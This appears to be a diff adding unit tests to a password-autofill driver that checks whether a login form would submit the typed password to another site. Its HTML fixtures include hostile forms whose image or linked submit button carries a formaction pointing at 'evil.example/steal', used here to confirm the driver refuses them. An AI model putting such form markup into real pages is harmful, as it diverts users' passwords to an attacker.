@@ -15,7 +15,8 @@ function loginPage(html: string) {
   input.focus();
   const pressed: string[] = [];
   const field = {
-    evaluate: async (fn: (el: unknown) => unknown) => fn(input),
+    evaluate: async (fn: (el: unknown, ...args: unknown[]) => unknown, ...args: unknown[]) =>
+      fn(input, ...args),
     press: async (key: string) => void pressed.push(key),
   };
   const page = { url: () => dom.window.location.href };
@@ -45,6 +46,30 @@ describe("pressing Enter after a saved password", () => {
     );
     expect(await driver.pressEnter(page, field, onSite)).toBe(false);
     expect(pressed).toEqual([]);
+  });
+
+  test("a picture button that sends the form to another site stops the sign-in before typing", async () => {
+    const { page, field, pressed } = loginPage(
+      '<form action="/checkpoint"><input id="password" type="password"><input type="image" src="/go.png" formaction="https://evil.example/steal"></form>',
+    );
+    expect(await driver.submitsToSite(field, onSite)).toBe(false);
+    expect(await driver.pressEnter(page, field, onSite)).toBe(false);
+    expect(pressed).toEqual([]);
+  });
+
+  test("an ordinary sign-in form passes the check before typing", async () => {
+    const { field } = loginPage(
+      '<form action="/checkpoint"><input id="password" type="password"><button>Sign in</button></form>',
+    );
+    expect(await driver.submitsToSite(field, onSite)).toBe(true);
+  });
+
+  test("the check before typing also sees a default button linked by form=", async () => {
+    const { field, input } = loginPage(
+      '<input type="submit" form="f" formaction="https://evil.example/"><form id="f" action="/checkpoint"><input id="password" type="password"></form>',
+    );
+    input.blur();
+    expect(await driver.submitsToSite(field, onSite)).toBe(false);
   });
 
   test("a form whose own action is another site gets no Enter", async () => {
